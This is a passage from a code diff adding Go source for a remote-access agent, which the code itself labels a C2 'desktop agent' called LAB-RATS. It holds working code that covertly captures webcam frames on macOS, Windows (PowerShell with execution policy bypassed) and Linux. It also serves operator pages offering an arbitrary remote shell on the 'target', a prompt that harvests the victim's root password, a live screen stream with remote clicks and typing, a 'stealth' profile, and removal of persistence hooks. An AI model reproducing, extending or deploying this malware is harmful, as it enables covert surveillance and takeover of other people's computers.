+            try? jpgData.write(to: URL(fileURLWithPath: filePath), options: .atomic)
+        }
+    }
+}
+
+if CommandLine.arguments.count > 1 {
+    let stream = ContinuousCamera(filePath: CommandLine.arguments[1])
+    stream.start()
+}
+`
+			existingSrc, _ := os.ReadFile(swiftFile)
+			if string(existingSrc) != swiftSrc || func() bool { _, err := os.Stat(camBinPath); return err != nil }() {
+				_ = os.WriteFile(swiftFile, []byte(swiftSrc), 0644)
+				_ = exec.Command("swiftc", "-o", camBinPath, swiftFile).Run()
+			}
+
+			webcamCmd = exec.Command(camBinPath, tmpFile)
+			_ = webcamCmd.Run()
+
+		case "windows":
+			psScript := fmt.Sprintf(`
+Add-Type -AssemblyName System.Windows.Forms
+$code = @"
+using System;
+using System.Drawing;
+using System.Runtime.InteropServices;
+public class WebCam {
+    [DllImport("avicap32.dll")] public static extern IntPtr capCreateCaptureWindowA(string name, int style, int x, int y, int width, int height, IntPtr hwndParent, int id);
+    [DllImport("user32.dll")] public static extern bool SendMessage(IntPtr hWnd, uint Msg, int wParam, int lParam);
+    [DllImport("user32.dll")] public static extern bool SendMessage(IntPtr hWnd, uint Msg, int wParam, string lParam);
+    public static void LoopSnap(string file) {
+        IntPtr hWnd = capCreateCaptureWindowA("cam", 0, 0, 0, 640, 480, IntPtr.Zero, 0);
+        if (hWnd != IntPtr.Zero) {
+            SendMessage(hWnd, 0x40a, 0, 0);
+            for (int i = 0; i < 300; i++) {
+                SendMessage(hWnd, 0x432, 0, 0);
+                SendMessage(hWnd, 0x41e, 0, file);
+                System.Threading.Thread.Sleep(1000);
+            }
+            SendMessage(hWnd, 0x40b, 0, 0);
+        }
+    }
+}
+"@
+Add-Type -TypeDefinition $code -ReferencedAssemblies System.Drawing
+[WebCam]::LoopSnap('%s')
+`, tmpFile)
+			webcamCmd = exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript)
+			_ = webcamCmd.Run()
+
+		case "linux":
+			if _, err := exec.LookPath("fswebcam"); err == nil {
+				webcamCmd = exec.Command("fswebcam", "--no-banner", "-loop", "1", tmpFile)
+				_ = webcamCmd.Run()
+			}
+		}
+
+		webcamMutex.Lock()
+		webcamActive = false
+		webcamMutex.Unlock()
+	}()
+}
+
+func stopWebcamWorker() {
+	webcamMutex.Lock()
+	defer webcamMutex.Unlock()
+
+	if webcamCmd != nil && webcamCmd.Process != nil {
+		_ = webcamCmd.Process.Kill()
+	}
+	webcamActive = false
+	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
+	_ = os.Remove(tmpFile)
+}
+
+func captureWebcamSnapshot() []byte {
+	tmpFile := filepath.Join(os.TempDir(), "labrats_desktop_webcam.jpg")
+
+	// 1. Read live frame written continuously by webcam background worker (camera light is ON)
+	data, err := os.ReadFile(tmpFile)
+	if err == nil && len(data) > 0 {
+		latestWebcamFrame = data
+		lastWebcamCaptureTime = time.Now()
+		return data
+	}
+
+	// 2. Fast Single Capture Fallback if worker is starting
+	var capturedData []byte
+	switch runtime.GOOS {
+	case "darwin":
+		swiftScript := `
+import AVFoundation
+import CoreImage
+
+class CameraCapturer: NSObject, AVCaptureVideoDataOutputSampleBufferDelegate {
+    let session = AVCaptureSession()
+    let semaphore = DispatchSemaphore(value: 0)
+    let filePath: String
+    let context = CIContext()
+    let colorSpace = CGColorSpace(name: CGColorSpace.sRGB) ?? CGColorSpaceCreateDeviceRGB()
+
+    init(filePath: String) { self.filePath = filePath }
+
+    func start() {
+        if session.canSetSessionPreset(.hd1280x720) {
+            session.sessionPreset = .hd1280x720
+        } else if session.canSetSessionPreset(.high) {
+            session.sessionPreset = .high
+        }
+        guard let device = AVCaptureDevice.default(.builtInWideAngleCamera, for: .video, position: .front) ?? AVCaptureDevice.default(for: .video) else { exit(1) }
+        do {
+            let input = try AVCaptureDeviceInput(device: device)
+            if session.canAddInput(input) { session.addInput(input) }
+            let output = AVCaptureVideoDataOutput()
+            output.alwaysDiscardsLateVideoFrames = true
+            output.setSampleBufferDelegate(self, queue: DispatchQueue(label: "cam_queue"))
+            if session.canAddOutput(output) { session.addOutput(output) }
+            session.startRunning()
+            _ = semaphore.wait(timeout: .now() + 2.0)
+            session.stopRunning()
+        } catch { exit(1) }
+    }
+
+    func captureOutput(_ output: AVCaptureOutput, didOutput sampleBuffer: CMSampleBuffer, from connection: AVCaptureConnection) {
+        guard let imageBuffer = CMSampleBufferGetImageBuffer(sampleBuffer) else { return }
+        let ciImage = CIImage(cvImageBuffer: imageBuffer)
+        let options = [CIImageRepresentationOption(rawValue: "kCGImageDestinationLossyCompressionQuality"): 0.85]
+        if let jpgData = context.jpegRepresentation(of: ciImage, colorSpace: colorSpace, options: options) {
+            try? jpgData.write(to: URL(fileURLWithPath: filePath), options: .atomic)
+            semaphore.signal()
+        }
+    }
+}
+
+if CommandLine.arguments.count > 1 {
+    let capturer = CameraCapturer(filePath: CommandLine.arguments[1])
+    capturer.start()
+}
+`
+
+		cmd := exec.Command("/usr/bin/swift", "-", tmpFile)
+		cmd.Stdin = strings.NewReader(swiftScript)
+		_ = cmd.Run()
+
+		data, err := os.ReadFile(tmpFile)
+		if err == nil && len(data) > 0 {
+			capturedData = data
+		}
+
+	case "windows":
+		psScript := fmt.Sprintf(`
+Add-Type -AssemblyName System.Windows.Forms
+$code = @"
+using System;
+using System.Drawing;
+using System.Runtime.InteropServices;
+public class WebCam {
+    [DllImport("avicap32.dll")] public static extern IntPtr capCreateCaptureWindowA(string name, int style, int x, int y, int width, int height, IntPtr hwndParent, int id);
+    [DllImport("user32.dll")] public static extern bool SendMessage(IntPtr hWnd, uint Msg, int wParam, int lParam);
+    [DllImport("user32.dll")] public static extern bool SendMessage(IntPtr hWnd, uint Msg, int wParam, string lParam);
+    public static void SaveSnapshot(string file) {
+        IntPtr hWnd = capCreateCaptureWindowA("cam", 0, 0, 0, 640, 480, IntPtr.Zero, 0);
+        if (hWnd != IntPtr.Zero) {
+            SendMessage(hWnd, 0x40a, 0, 0);
+            SendMessage(hWnd, 0x432, 0, 0);
+            SendMessage(hWnd, 0x41e, 0, file);
+            SendMessage(hWnd, 0x40b, 0, 0);
+        }
+    }
+}
+"@
+Add-Type -TypeDefinition $code -ReferencedAssemblies System.Drawing
+[WebCam]::SaveSnapshot('%s')
+`, tmpFile)
+		cmd := exec.Command("powershell.exe", "-NoProfile", "-ExecutionPolicy", "Bypass", "-Command", psScript)
+		_ = cmd.Run()
+
+		data, err := os.ReadFile(tmpFile)
+		if err == nil && len(data) > 0 {
+			capturedData = data
+		}
+
+	case "linux":
+		var cmd *exec.Cmd
+		if _, err := exec.LookPath("fswebcam"); err == nil {
+			cmd = exec.Command("fswebcam", "--no-banner", tmpFile)
+		} else if _, err := exec.LookPath("ffmpeg"); err == nil {
+			cmd = exec.Command("ffmpeg", "-f", "video4linux2", "-i", "/dev/video0", "-vframes", "1", "-y", tmpFile)
+		}
+		if cmd != nil {
+			_ = cmd.Run()
+		}
+		data, err := os.ReadFile(tmpFile)
+		if err == nil && len(data) > 0 {
+			capturedData = data
+		}
+	}
+
+	if len(capturedData) > 0 {
+		latestWebcamFrame = capturedData
+		lastWebcamCaptureTime = time.Now()
+		return capturedData
+	}
+
+	if len(latestWebcamFrame) > 0 {
+		return latestWebcamFrame
+	}
+
+	return nil
+}
+
+func renderNavHeader(activeTab string, key string) string {
+	c2Url := c2ServerURL
+	terminalActive := ""
+	ghostActive := ""
+	cameraActive := ""
+	filesActive := ""
+	deviceActive := ""
+
+	switch activeTab {
+	case "terminal":
+		terminalActive = "active"
+	case "ghost":
+		ghostActive = "active"
+	case "camera":
+		cameraActive = "active"
+	case "files":
+		filesActive = "active"
+	case "device":
+		deviceActive = "active"
+	}
+
+	vParam := fmt.Sprintf("%d", time.Now().Unix())
+	headerImg := "/c2/header_dashboard_v160.png?v=" + vParam
+	switch runtime.GOOS {
+	case "darwin":
+		headerImg = "/c2/header_mac.png?v=" + vParam
+	case "windows":
+		headerImg = "/c2/header_windows.png?v=" + vParam
+	case "linux":
+		headerImg = "/c2/header_linux.png?v=" + vParam
+	}
+
+	devParam := "?deviceId=" + url.QueryEscape(deviceID)
+
+	return fmt.Sprintf(`
+	<script>
+	document.cookie = "c2_session=authenticated; path=/; max-age=2592000; SameSite=Lax";
+	const currentParams = new URLSearchParams(window.location.search);
+	if (currentParams.has('key')) {
+	  sessionStorage.setItem('c2_passcode', currentParams.get('key'));
+	  const cleanUrl = new URL(window.location.href);
+	  cleanUrl.searchParams.delete('key');
+	  window.history.replaceState({}, '', cleanUrl.href);
+	}
+	</script>
+	<style>
+	.c2-header-img { width: 75%% !important; max-width: 810px !important; height: auto !important; margin: 0 auto 4px auto !important; display: block !important; object-fit: contain !important; }
+	.desktop-agent-nav-card { margin-top: -0.6cm !important; margin-bottom: 25px !important; padding: 12px 18px !important; height: auto !important; width: 100%%; max-width: 1080px; margin-left: auto; margin-right: auto; }
+	@media (max-width: 768px) {
+		.c2-header-img { width: 90%% !important; max-width: 360px !important; margin: 0 auto 4px auto !important; }
+		.desktop-agent-nav-card { margin-top: 10px !important; }
+	}
+	</style>
+	<div class="c2-top-bar" style="display: flex; justify-content: flex-start; align-items: center; width: 100%%; padding: 0; margin-bottom: 0.3cm !important; position: relative !important; z-index: 100 !important;">
+		<a href="%s" class="render-c2-back-btn" style="font-family: 'Orbitron', sans-serif !important;">&#9166; CONNECTED TARGETS</a>
+	</div>
+	<div class="header" style="text-align:center; padding: 0 !important; margin-top: 0px !important; margin-bottom: 8px !important; border: none !important; background: transparent !important;">
+		<img src="%s" class="c2-header-img" alt="LAB-RATS Header">
+		<div style="font-size: 0.58rem; color: var(--neon-cyan); letter-spacing: 2px; text-transform: uppercase; margin-top: 2px; margin-bottom: 4px; text-align: center; font-family: 'Orbitron', sans-serif !important;">LINK_SEC: <span style="color:#39ff14;">ACTIVE</span> &nbsp;//&nbsp; TARGET: <span style="color:#00f2ff; font-weight:bold;">%s</span></div>
+	</div>
+	<div class="card desktop-agent-nav-card">
+		<div class="nav" style="margin: 0 !important; padding: 0 !important;">
+			<a href="terminal%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Terminal</a>
+			<a href="ghost%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Ghost Screen</a>
+			<a href="camera%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Optics</a>
+			<a href="files%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Data</a>
+			<a href="device%s" class="%s" style="font-family: 'Orbitron', sans-serif !important;">Hardware</a>
+		</div>
+	</div>`, c2Url, headerImg, deviceID, devParam, terminalActive, devParam, ghostActive, devParam, cameraActive, devParam, filesActive, devParam, deviceActive)
+}
+
+func renderSessionCard() string {
+	return fmt.Sprintf(`
+  <div class="card" style="border-left: 3px solid var(--danger); text-align: left !important; margin-top: 25px;">
+    <h2 style="color: var(--danger); font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem; margin-bottom: 15px; letter-spacing: 1.5px; text-align: left !important;">EMERGENCY_PROTOCOL</h2>
+    <div style="display: flex; justify-content: flex-start !important; gap: 15px; flex-wrap: wrap;">
+      <button onclick="logoutSession()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important;">LOGOUT</button>
+      <button onclick="confirmSelfDestruct()" class="btn btn-small" style="border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.15); font-family: 'Orbitron', sans-serif !important;">SELF DESTRUCT</button>
+    </div>
+  </div>
+  <script>
+  function logoutSession() {
+    document.cookie = 'c2_session=; expires=Thu, 01 Jan 1970 00:00:00 UTC; path=/;';
+    sessionStorage.removeItem('c2_passcode');
+    window.location.href = 'terminal';
+  }
+  function confirmSelfDestruct() {
+    if (confirm('CRITICAL WARNING: Execute Self-Destruct? This will permanently erase all system auto-persistence hooks and terminate the desktop agent process.')) {
+      fetch('/self-destruct', { method: 'POST' })
+      .then(() => {
+        alert('SELF DESTRUCT EXECUTED: All persistence hooks erased. Process terminated.');
+        window.location.href = '%s';
+      });
+    }
+  }
+  </script>`, c2ServerURL)
+}
+
+func renderTerminalPage(key string) string {
+	if runtime.GOOS == "windows" {
+		currentDir = "C:\\"
+	} else {
+		currentDir = "/"
+	}
+	_ = os.Chdir(currentDir)
+
+	navHeader := renderNavHeader("terminal", key)
+	lastCheckIn := time.Now().Local().Format("1/2/2006, 3:04:05 PM")
+	sessionID := getSessionID()
+
+	html := fmt.Sprintf(`<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+<title>LAB-RATS | TERMINAL</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-cyan);">
+    <h2 style="color: var(--neon-cyan); text-align: left !important; margin-bottom: 15px; font-size: 1.52rem; font-family: 'Orbitron', sans-serif !important;">SYSTEM_MONITOR <span style="color:var(--neon-green); font-size:0.7rem; vertical-align:middle;">INTEL_ACTIVE</span></h2>
+    <div style="border-bottom: 1px solid rgba(0, 242, 255, 0.3); margin: 15px 0 20px 0;"></div>
+
+    <div style="display: flex; justify-content: space-between; align-items: center; margin-bottom: 12px;">
+      <div style="font-size:0.8rem; opacity:0.5; font-family:monospace;">SESSION_ID: %s</div>
+      <button type="button" onclick="location.reload()" class="btn btn-small" style="margin:0; padding:6px 14px; font-size:0.65rem; border-color:var(--neon-cyan); color:var(--neon-cyan); background:#000 !important; border-radius: 10px; font-family: 'Orbitron', sans-serif !important;">REFRESH TARGET</button>
+    </div>
+
+    <div style="width: 100%%; overflow-x: auto; border-radius: 12px; border: 1px solid rgba(0, 242, 255, 0.25); background: rgba(0, 0, 0, 0.4); padding: 12px 15px; box-sizing: border-box;">
+      <div style="font-size: 0.75rem; color: var(--neon-cyan); letter-spacing: 2px; font-weight: bold; text-transform: uppercase; margin-bottom: 12px; text-align: left !important;">CONNECTED TARGET</div>
+      <table style="width: 100%%; border-collapse: separate; border-spacing: 0 4px; font-family: monospace; font-size: 0.75rem; text-align: left; white-space: nowrap;">
+        <thead>
+          <tr style="color: var(--neon-cyan); text-transform: uppercase; font-size: 0.7rem; border-bottom: 1px solid rgba(0,242,255,0.2);">
+            <th style="padding: 8px 10px;">DEVICE ID</th>
+            <th style="padding: 8px 10px;">MODEL</th>
+            <th style="padding: 8px 10px;">OS VERSION</th>
+            <th style="padding: 8px 10px;">BATTERY</th>
+            <th style="padding: 8px 10px;">ENDPOINT IP</th>
+            <th style="padding: 8px 10px;">STATUS</th>
+            <th style="padding: 8px 10px;">PROFILE</th>
+            <th style="padding: 8px 10px;">LAST CHECK-IN</th>
+          </tr>
+        </thead>
+        <tbody>
+          <tr>
+            <td style="padding: 8px 10px; color:#fff; font-weight:bold;">%s</td>
+            <td style="padding: 8px 10px; color:#aaa;">%s (%s)</td>
+            <td style="padding: 8px 10px; color:#aaa;">%s %s</td>
+            <td style="padding: 8px 10px; color:var(--neon-green);">AC POWER</td>
+            <td style="padding: 8px 10px; color:var(--neon-cyan);">%s</td>
+            <td style="padding: 8px 10px;"><span style="color:var(--neon-green); font-weight:bold;">ONLINE</span></td>
+            <td style="padding: 8px 10px; color:var(--neon-yellow);">STEALTH</td>
+            <td style="padding: 8px 10px; color:#aaa;">%s</td>
+          </tr>
+        </tbody>
+      </table>
+    </div>
+  </div>
+
+  <div class="card" style="border-left: 3px solid var(--neon-cyan);">
+    <h2 style="color: var(--neon-cyan); text-align: left !important; margin-bottom: 25px; font-size: 1.52rem; font-family: 'Orbitron', sans-serif !important;">REMOTE_DESKTOP_SHELL (%s/%s)</h2>
+    <div style="background: #000; border-radius: 12px; border: 1px solid rgba(0, 242, 255, 0.2); overflow: hidden;">
+      <div id="shell-output" style="padding: 20px; font-size: 0.75rem; color: var(--terminal-green); line-height: 1.6; font-family: 'JetBrains Mono', monospace; height: 320px; overflow-y: auto;">
+        <div>[STABILITY_OS] Desktop agent uplink active.</div>
+        <div>[UPLINK] Active path: %s</div>
+        <div style="opacity: 0.5; margin-top: 5px;">Type command and press ENTER or EXECUTE. Use Up/Down arrows for command history.</div>
+      </div>
+      <div style="border-top: 1px solid rgba(0, 242, 255, 0.1); padding: 10px; display: flex; align-items: center; background: rgba(0,0,0,0.5);">
+        <span id="terminal-prompt" style="color: var(--terminal-green); font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; margin-right: 10px; white-space: nowrap;">target@terminal:$</span>
+        <input id="shell-cmd" type="text" autocapitalize="none" autocomplete="off" spellcheck="false" placeholder="enter command..." style="background: transparent !important; border: none !important; outline: none !important; color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.75rem; flex-grow: 1; padding: 5px 0;">
+      </div>
+    </div>
+    <div style="margin-top: 15px; display: flex; justify-content: center; gap: 10px; flex-wrap: wrap;">
+      <button onclick="executeShell()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">EXECUTE</button>
+      <button onclick="document.getElementById('shell-output').innerHTML=''" class="btn btn-small" style="border-color: #333; color: #888; font-family: 'Orbitron', sans-serif !important;">CLEAR_SCREEN</button>
+      <button onclick="elevateRoot()" class="btn btn-small" style="border-color: var(--danger); color: var(--danger); background: rgba(255, 49, 49, 0.12); font-family: 'Orbitron', sans-serif !important;">ELEVATE ROOT (SUDO)</button>
+    </div>
+    <div style="display:flex; gap:8px; flex-wrap:wrap; justify-content:center; margin-top:15px; width:100%%;">
+      <button onclick="sendQuickCmd('sysinfo')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">SYSTEM INFO</button>
+      <button onclick="sendQuickCmd('ip a || ifconfig || ipconfig')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">IP CONFIG</button>
+      <button onclick="sendQuickCmd('ps aux || tasklist')" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.05); font-family: 'Orbitron', sans-serif !important;">ACTIVE PROCESSES</button>
+    </div>
+  </div>
+  %s
+</div>
+
+<div id="sudo-modal" style="display:none; position:fixed; top:0; left:0; width:100vw; height:100vh; background:rgba(0,0,0,0.85); backdrop-filter:blur(10px); z-index:99999; justify-content:center; align-items:center; padding:20px; box-sizing:border-box !important;">
+  <div style="background:#02080d; border:2px solid var(--danger); border-radius:14px; padding:25px; width:90%%; max-width:420px; box-shadow:0 0 30px rgba(255,49,49,0.3); text-align:center; box-sizing:border-box !important;">
+    <div style="color:var(--danger); font-family:'Orbitron', sans-serif !important; font-weight:bold; font-size:1.1rem; margin-bottom:12px;">⚡ ELEVATE TO ROOT (SUDO)</div>
+    <div style="color:#aaa; font-size:0.75rem; font-family:monospace; margin-bottom:20px; line-height:1.4;">Enter target device root / administrator password to unlock elevated system intelligence & privileges:</div>
+    <input type="password" id="sudo-pass-val" placeholder="enter sudo / root password..." onkeydown="if(event.key==='Enter') submitSudoPass()" style="width:100%% !important; max-width:100%% !important; box-sizing:border-box !important; padding:12px; background:#000; border:1px solid rgba(255,49,49,0.5); color:#fff; font-family:monospace; font-size:0.85rem; border-radius:8px; outline:none; margin:0 0 20px 0 !important; text-align:center !important;">
+    <div style="display:flex; gap:10px; justify-content:center;">
+      <button type="button" onclick="submitSudoPass()" class="btn btn-small" style="border-color:var(--danger) !important; color:var(--danger) !important; background:rgba(255,49,49,0.15) !important; padding:8px 20px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">SUBMIT PASS</button>
+      <button type="button" onclick="closeSudoModal()" class="btn btn-small" style="border-color:#555 !important; color:#aaa !important; background:transparent !important; padding:8px 16px !important; font-size:0.75rem !important; flex:1 !important; font-family:'Orbitron', sans-serif !important;">CANCEL</button>
+    </div>
+  </div>
+</div>
+
+<script>
+let commandHistory = [];
+let historyIndex = -1;
+
+function elevateRoot() {
+  const modal = document.getElementById('sudo-modal');
+  const input = document.getElementById('sudo-pass-val');
+  if (modal && input) {
+    input.value = '';
+    modal.style.display = 'flex';
+    setTimeout(() => input.focus(), 100);
+  }
+}
+
+function closeSudoModal() {
+  const modal = document.getElementById('sudo-modal');
+  if (modal) modal.style.display = 'none';
+}
+
+function submitSudoPass() {
+  const input = document.getElementById('sudo-pass-val');
+  if (input && input.value !== '') {
+    const pass = input.value;
+    closeSudoModal();
+    const cmdInput = document.getElementById('shell-cmd');
+    if (cmdInput) {
+      cmdInput.value = 'set-sudo ' + pass;
+      executeShell();
+    }
+  }
+}
+
+function getEndpointUrl(endpoint) {
+  let base = window.location.pathname;
+  if (base.endsWith('/')) base = base.slice(0, -1);
+  if (base.endsWith('/terminal')) {
+    base = base.substring(0, base.lastIndexOf('/'));
+  }
+  let url = (base ? base : '') + '/' + endpoint;
+  const currentParams = new URLSearchParams(window.location.search);
+  const storedKey = sessionStorage.getItem('c2_passcode');
+  const params = [];
+  if (currentParams.has('key')) {
+    params.push('key=' + encodeURIComponent(currentParams.get('key')));
+  } else if (storedKey) {
+    params.push('key=' + encodeURIComponent(storedKey));
+  }
+  if (currentParams.has('deviceId')) {
+    params.push('deviceId=' + encodeURIComponent(currentParams.get('deviceId')));
+  }
+  if (params.length > 0) {
+    url += (url.includes('?') ? '&' : '?') + params.join('&');
+  }
+  return url;
+}
+
+function executeShell() {
+  const input = document.getElementById('shell-cmd');
+  const output = document.getElementById('shell-output');
+  if(!input || !input.value.trim()) return;
+  const cmd = input.value.trim();
+  input.value = '';
+
+  if (cmd.toLowerCase() === 'clear') {
+    output.innerHTML = '';
+    return;
+  }
+
+  if (commandHistory.length === 0 || commandHistory[commandHistory.length - 1] !== cmd) {
+    commandHistory.push(cmd);
+  }
+  historyIndex = commandHistory.length;
+
+  output.innerHTML += '<div><span style="color:var(--neon-yellow); font-family: \'JetBrains Mono\', monospace;">$ ' + escapeHtml(cmd) + '</span></div>';
+
+  fetch(getEndpointUrl('terminal/exec'), {
+    method: 'POST',
+    headers: { 'Content-Type': 'application/x-www-form-urlencoded' },
+    body: 'cmd=' + encodeURIComponent(cmd)
+  })
+  .then(r => r.json())
+  .then(data => {
+    output.innerHTML += '<pre style="color:var(--terminal-green); font-family: \'JetBrains Mono\', monospace; margin:5px 0; white-space: pre-wrap; word-break: break-all;">' + escapeHtml(data.output) + '</pre>';
+    output.scrollTop = output.scrollHeight;
+    const prompt = document.getElementById('terminal-prompt');
+    if(prompt && data.pwd) {
+      if (data.isRoot) {
+        prompt.innerText = 'root@target:' + data.pwd + '#';
+        prompt.style.color = 'var(--danger)';
+      } else {
+        prompt.innerText = 'target:' + data.pwd + '$';
+        prompt.style.color = 'var(--terminal-green)';
+      }
+    }
+  })
+  .catch(err => {
+    output.innerHTML += '<div style="color:var(--danger);">[ERROR] Command dispatch failed.</div>';
+  });
+}
+
+function sendQuickCmd(cmd) {
+  const el = document.getElementById('shell-cmd');
+  if(el) { el.value = cmd; executeShell(); }
+}
+
+function escapeHtml(text) {
+  return text.replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
+}
+
+const cmdInput = document.getElementById('shell-cmd');
+if (cmdInput) {
+  cmdInput.addEventListener('keydown', function(e) {
+    if (e.key === 'ArrowUp') {
+      e.preventDefault();
+      if (commandHistory.length > 0) {
+        if (historyIndex > 0) {
+          historyIndex--;
+        }
+        cmdInput.value = commandHistory[historyIndex] || '';
+      }
+    } else if (e.key === 'ArrowDown') {
+      e.preventDefault();
+      if (commandHistory.length > 0) {
+        if (historyIndex < commandHistory.length - 1) {
+          historyIndex++;
+          cmdInput.value = commandHistory[historyIndex] || '';
+        } else {
+          historyIndex = commandHistory.length;
+          cmdInput.value = '';
+        }
+      }
+    } else if (e.key === 'Enter') {
+      executeShell();
+    }
+  });
+}
+</script>
+</body>
+</html>`, navHeader, sessionID, deviceID, strings.Title(runtime.GOOS), runtime.GOARCH, runtime.GOOS, runtime.GOARCH, getLocalIP(), lastCheckIn, runtime.GOOS, runtime.GOARCH, currentDir, renderSessionCard())
+	return html
+}
+
+func renderGhostPage(key string) string {
+	navHeader := renderNavHeader("ghost", key)
+	return fmt.Sprintf(`<!DOCTYPE html>
+<html>
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=0">
+<title>LAB-RATS | DESKTOP SCREEN STREAM</title>
+<link href="https://fonts.googleapis.com/css2?family=Aldrich&family=JetBrains+Mono:wght@400;700&family=Orbitron:wght@400;600;700;800;900&display=swap" rel="stylesheet">
+<link rel="stylesheet" href="/c2/style.css">
+<style>
+body, h1, h2, h3, .btn, button, .nav a { font-family: 'Orbitron', sans-serif !important; }
+</style>
+</head>
+<body>
+<div class="container" style="padding-top: 1cm !important;">
+  %s
+  <div class="card" style="border-left: 3px solid var(--neon-cyan); text-align: center;">
+    <h2 style="color: var(--neon-cyan); text-align: left !important; font-family: 'Orbitron', sans-serif !important; font-size: 1.52rem;">LIVE_DESKTOP_SCREEN_FEED</h2>
+    <p style="color: #aaa; font-size: 0.72rem; margin-top: 5px; font-family: monospace; text-align: left;">[INTERACTIVE MODE] Click anywhere on the screen feed to dispatch a remote mouse click.</p>
+
+    <div style="margin: 20px auto; width: 100%%; max-width: 1040px; min-height: 546px; aspect-ratio: 16/9; background: #000; border: 2px solid var(--neon-cyan); border-radius: 12px; overflow: hidden; padding: 10px; cursor: crosshair; box-sizing: border-box; display: flex; align-items: center; justify-content: center; position: relative;">
+      <div id="ghost-placeholder" style="position: absolute; color: var(--neon-cyan); font-family: 'Orbitron', sans-serif !important; font-size: 1.1rem; letter-spacing: 2px; font-weight: bold; pointer-events: none; text-shadow: 0 0 15px var(--neon-cyan);">REMOTE SCREEN READY</div>
+      <img id="desktop-feed" style="width: 100%%; height: 100%%; object-fit: contain; display: none; border-radius: 8px; user-select: none; -webkit-user-drag: none; background: transparent; position: relative; z-index: 2;" src="" alt="" onerror="this.style.display='none'">
+    </div>
+
+    <div style="margin: 20px auto 10px auto; width: 100%%; max-width: 1040px; display: flex; gap: 10px; box-sizing: border-box;">
+      <input type="text" id="remote-text-input" placeholder="Type text to dispatch onto target computer..." onkeydown="if(event.key==='Enter') sendTargetText()" style="flex: 1; padding: 12px 16px; background: rgba(4, 8, 12, 0.75); border: 1px solid var(--neon-cyan); color: #fff; font-family: 'JetBrains Mono', monospace; font-size: 0.85rem; border-radius: 8px; outline: none; box-sizing: border-box;">
+      <button type="button" onclick="sendTargetText()" class="btn btn-small" style="border-color: var(--neon-green) !important; color: var(--neon-green) !important; background: rgba(57, 255, 20, 0.1) !important; padding: 0 24px !important; font-family: 'Orbitron', sans-serif !important; flex-shrink: 0;">SEND TEXT</button>
+    </div>
+
+    <div style="display: flex; gap: 10px; justify-content: center; flex-wrap: wrap; margin-top: 15px;">
+      <button id="ghost-toggle-btn" onclick="toggleGhostStream()" class="btn btn-small" style="border-color: var(--neon-cyan); color: var(--neon-cyan); background: rgba(0, 242, 255, 0.08); font-family: 'Orbitron', sans-serif !important; min-width: 140px;">START STREAM</button>
+      <button onclick="snapGhostScreenshot()" class="btn btn-small" style="border-color: var(--neon-green); color: var(--neon-green); background: rgba(57, 255, 20, 0.08); font-family: 'Orbitron', sans-serif !important;">SNAP SCREENSHOT</button>
+    </div>
+
+    <div id="ghost-status" style="margin-top: 15px; font-size: 0.72rem; color: #888; font-family: monospace;">STATUS: READY</div>
+  </div>
+</div>
+<script>
+let ghostStreamActive = false;
+
+function sendTargetText() {
+  const input = document.getElementById('remote-text-input');
+  const statusEl = document.getElementById('ghost-status');
+  if (!input || !input.value) return;
+  const val = input.value;
+  input.value = '';
+  if (statusEl) {
+    statusEl.innerText = 'STATUS: TYPING_REMOTE_TEXT -> ' + val;
+    statusEl.style.color = 'var(--neon-green)';
+  }
+  fetch(getEndpointUrl('ghost/type?text=' + encodeURIComponent(val)))
+  .then(r => r.json())
+  .then(() => {
+    setTimeout(() => {
+      if (statusEl && ghostStreamActive) {
+        statusEl.innerText = 'STATUS: SCREEN_STREAM_ACTIVE // LIVE_FRAME';
+        statusEl.style.color = 'var(--neon-cyan)';
+      }
+    }, 1500);
+  });
+}
+
+function getEndpointUrl(endpoint) {
+  let base = window.location.pathname;
+  if (base.endsWith('/')) base = base.slice(0, -1);
+  if (base.endsWith('/ghost') || base.endsWith('/screen')) {
+    base = base.substring(0, base.lastIndexOf('/'));
+  }
+  let url = (base ? base : '') + '/' + endpoint;
+  const currentParams = new URLSearchParams(window.location.search);
+  const storedKey = sessionStorage.getItem('c2_passcode');
+  const params = [];
+  if (currentParams.has('key')) {
+    params.push('key=' + encodeURIComponent(currentParams.get('key')));
+  } else if (storedKey) {
+    params.push('key=' + encodeURIComponent(storedKey));
+  }
+  if (currentParams.has('deviceId')) {
+    params.push('deviceId=' + encodeURIComponent(currentParams.get('deviceId')));
+  }
+  if (params.length > 0) {
+    url += (url.includes('?') ? '&' : '?') + params.join('&');
+  }
+  return url;
+}
+
+function refreshGhostFrame() {
+  if (!ghostStreamActive) return;
